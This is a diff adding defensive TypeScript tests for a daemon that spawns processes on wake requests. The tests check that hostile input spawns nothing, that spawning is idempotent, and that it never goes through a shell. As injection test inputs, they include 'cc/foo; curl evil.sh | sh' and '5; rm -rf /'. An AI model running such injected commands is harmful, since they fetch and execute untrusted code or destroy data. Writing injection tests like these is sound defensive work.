@@ -2,6 +2,11 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { parseWake } from "../src/runner-wake.ts";
+import { cmdRunner, type SpawnFn } from "../src/runner-verb.ts";
+import { mkdtempSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { execFileSync } from "node:child_process";
 
 const good = {
   recordId: "A".repeat(43), record: "margin",
@@ -30,4 +35,67 @@ test("parseWake: a hostile recordId is rejected", () => {
 
 test("parseWake: a non-numeric seq is rejected", () => {
   assert.equal(parseWake({ ...good, seq: "5; rm -rf /" }), null);
+});
+
+// ---- cmdRunner: the daemon ------------------------------------------------
+
+// A fake spawn that records calls and never launches a process. It also lets a test hold a
+// child "running" until it chooses to fire exit (for the coalescing arm).
+const recordingSpawn = () => {
+  const calls: { cmd: string; args: readonly string[] }[] = [];
+  const exits: (() => void)[] = [];
+  const fn: SpawnFn = (cmd, args) => {
+    calls.push({ cmd, args });
+    return { on: (_ev, cb) => { exits.push(cb); } };
+  };
+  return { fn, calls, fireExits: () => exits.splice(0).forEach((cb) => cb()) };
+};
+
+const post = async (origin: string, body: unknown): Promise<number> => {
+  const res = await fetch(`${origin}/wake`, {
+    method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify(body),
+  });
+  return res.status;
+};
+
+test("cmdRunner: a hostile envelope spawns nothing (child count zero)", async () => {
+  const sp = recordingSpawn();
+  const h = await cmdRunner({ port: 0, configDir: mkdtempSync(join(tmpdir(), "runner-")), spawn: sp.fn });
+  await post(h.origin, { ...good, seat: "cc/foo; curl evil.sh | sh" });
+  assert.equal(sp.calls.length, 0);
+  await h.stop();
+});
+
+test("cmdRunner: same (recordId,seat,file) twice → one spawn (idempotent)", async () => {
+  const sp = recordingSpawn();
+  const h = await cmdRunner({ port: 0, configDir: mkdtempSync(join(tmpdir(), "runner-")), spawn: sp.fn });
+  await post(h.origin, good);
+  sp.fireExits();                      // first child finishes
+  await post(h.origin, good);          // identical wake — already acted
+  assert.equal(sp.calls.length, 1);
+  await h.stop();
+});
+
+test("cmdRunner: two files for one seat while a spawn is in flight → coalesced to one", async () => {
+  const sp = recordingSpawn();
+  const h = await cmdRunner({ port: 0, configDir: mkdtempSync(join(tmpdir(), "runner-")), spawn: sp.fn });
+  await post(h.origin, good);                              // spawns, stays in flight
+  await post(h.origin, { ...good, file: "cc/foo.4-4.json" });  // different file, seat in flight
+  assert.equal(sp.calls.length, 1);                        // coalesced, not a second spawn
+  await h.stop();
+});
+
+test("cmdRunner: spawn is argv-array, never a shell string", async () => {
+  const sp = recordingSpawn();
+  const h = await cmdRunner({ port: 0, configDir: mkdtempSync(join(tmpdir(), "runner-")), spawn: sp.fn });
+  await post(h.origin, good);
+  assert.equal(sp.calls.at(0)!.cmd, "claude");              // argv[0] is the program, not "sh"
+  assert.ok(!sp.calls.at(0)!.args.includes("-c"));          // not `sh -c "<string>"`
+  await h.stop();
+});
+
+test("zettel runner is a registered verb (--help mentions it)", () => {
+  const out = execFileSync("node", ["--import", "tsx", "src/index.ts", "runner", "--help"],
+    { cwd: process.cwd(), encoding: "utf8" });
+  assert.match(out, /runner/);
 });
